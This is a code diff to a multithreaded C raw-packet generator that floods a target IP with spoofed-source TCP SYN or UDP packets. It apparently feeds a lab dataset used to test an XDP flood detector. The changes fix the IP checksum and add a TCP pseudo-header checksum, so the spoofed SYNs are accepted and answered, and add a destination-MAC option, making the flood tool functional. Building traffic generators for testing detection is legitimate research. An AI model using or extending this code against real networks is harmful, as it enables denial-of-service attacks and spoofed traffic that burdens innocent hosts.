@@ -37,21 +37,20 @@ struct thread_args {
     int ifindex;
     uint64_t sent;
     int use_udp;   // 0 = TCP SYN (original behavior), 1 = real UDP datagrams
+    unsigned char dst_mac[ETH_ALEN];  // broadcast unless given
 };
 
+// The IPv4 header checksum. Reads bytes, not uint16_t: reading the header
+// struct through another pointer type is undefined, and at -O2 the
+// compiler did read it before the fields were written, so every packet
+// had a wrong checksum and the kernel dropped it as a bad header.
 static uint16_t checksum(const void *data, size_t len) {
-    const uint16_t *buf = (const uint16_t *)data;
+    const unsigned char *p = (const unsigned char *)data;
     uint32_t sum = 0;
-    while (len > 1) {
-        sum += *buf++;
-        len -= 2;
-    }
-    if (len == 1) {
-        sum += *(const uint8_t *)buf;
-    }
-    sum = (sum >> 16) + (sum & 0xffff);
-    sum += (sum >> 16);
-    return (uint16_t)(~sum);
+    for (size_t i = 0; i + 1 < len; i += 2) sum += (uint32_t)(p[i] << 8 | p[i + 1]);
+    if (len & 1) sum += (uint32_t)(p[len - 1] << 8);
+    while (sum >> 16) sum = (sum & 0xffff) + (sum >> 16);
+    return htons((uint16_t)~sum);
 }
 
 static void *worker_loop(void *arg) {
@@ -86,14 +85,7 @@ static void *worker_loop(void *arg) {
     struct iovec iov[BATCH_SIZE];
     struct mmsghdr msgs[BATCH_SIZE];
 
-    // Real UDP datagrams, not TCP SYN packets relabeled - udp_flood used to
-    // call this same TCP-only path at a UDP-conventional port, which meant
-    // "udp_flood" in the dataset was never actually UDP traffic at all, and
-    // happened to be caught by the exact same kernel SYN-rate-limiter as
-    // volumetric_syn_flood. There's no UDP-specific rate limiter anywhere
-    // in xdp_prog.bpf.c (checked directly - it only bumps a UDP protocol
-    // counter, never inspects UDP headers), so genuine UDP flood traffic is
-    // expected to go undetected - another honest, documented gap, not a bug.
+    // TCP SYNs, or real UDP datagrams with proto "udp".
     const uint16_t ip_tot_len = t->use_udp
         ? sizeof(struct iphdr) + sizeof(struct udphdr)
         : sizeof(struct iphdr) + sizeof(struct tcphdr);
@@ -103,7 +95,7 @@ static void *worker_loop(void *arg) {
 
         // Layer 2: Ethernet Header (14 bytes)
         struct ethhdr *eth = (struct ethhdr *)packet_buf[i];
-        memset(eth->h_dest, 0xff, ETH_ALEN);
+        memcpy(eth->h_dest, t->dst_mac, ETH_ALEN);
         eth->h_source[0] = 0x02;
         eth->h_source[1] = 0x00;
         eth->h_source[2] = 0x00;
@@ -148,6 +140,17 @@ static void *worker_loop(void *arg) {
             tcph->syn = 1;
             tcph->window = htons(65535);
             tcph->check = 0;
+            // Pseudo-header + TCP header, so the receiver treats it as a
+            // real SYN (and answers it) rather than dropping a bad checksum.
+            unsigned char pseudo[12 + sizeof(struct tcphdr)];
+            memcpy(pseudo, &iph->saddr, 4);
+            memcpy(pseudo + 4, &iph->daddr, 4);
+            pseudo[8] = 0;
+            pseudo[9] = IPPROTO_TCP;
+            pseudo[10] = 0;
+            pseudo[11] = sizeof(struct tcphdr);
+            memcpy(pseudo + 12, tcph, sizeof(struct tcphdr));
+            tcph->check = checksum(pseudo, sizeof(pseudo));
         }
 
         iov[i].iov_base = packet_buf[i];
@@ -175,9 +178,11 @@ static void *worker_loop(void *arg) {
 
 int main(int argc, char **argv) {
     if (argc < 3) {
-        fprintf(stderr, "Usage: %s <target_ip> <src_ip_to_spoof> [threads] [interface] [port] [proto]\n", argv[0]);
+        fprintf(stderr, "Usage: %s <target_ip> <src_ip_to_spoof> [threads] [interface] [port] [proto] [dst_mac]\n", argv[0]);
         fprintf(stderr, "Example: sudo %s 198.51.100.1 198.51.100.2 4 veth-gen 80 tcp\n", argv[0]);
         fprintf(stderr, "[proto] is 'tcp' (default, SYN flood) or 'udp' (real UDP datagrams).\n");
+        fprintf(stderr, "[dst_mac] (aa:bb:cc:dd:ee:ff): the receiver's, so it handles the frames as its own\n"
+                        "traffic; default broadcast.\n");
         return 1;
     }
 
@@ -190,6 +195,13 @@ int main(int argc, char **argv) {
     const char *iface = (argc >= 5) ? argv[4] : "veth-gen";
     uint16_t port = (argc >= 6) ? atoi(argv[5]) : 80;
     int use_udp = (argc >= 7) ? (strcmp(argv[6], "udp") == 0) : 0;
+    unsigned char dst_mac[ETH_ALEN];
+    memset(dst_mac, 0xff, ETH_ALEN);
+    if (argc >= 8 && sscanf(argv[7], "%hhx:%hhx:%hhx:%hhx:%hhx:%hhx", &dst_mac[0], &dst_mac[1], &dst_mac[2],
+                            &dst_mac[3], &dst_mac[4], &dst_mac[5]) != 6) {
+        fprintf(stderr, "Error: dst_mac must look like aa:bb:cc:dd:ee:ff\n");
+        return 1;
+    }
 
     if (num_threads < 1) num_threads = 1;
     if (num_threads > 32) num_threads = 32;
@@ -232,6 +244,7 @@ int main(int argc, char **argv) {
         args[i].ifindex = ifindex;
         args[i].sent = 0;
         args[i].use_udp = use_udp;
+        memcpy(args[i].dst_mac, dst_mac, ETH_ALEN);
         if (pthread_create(&threads[i], NULL, worker_loop, &args[i]) != 0) {
             perror("pthread_create");
             return 1;
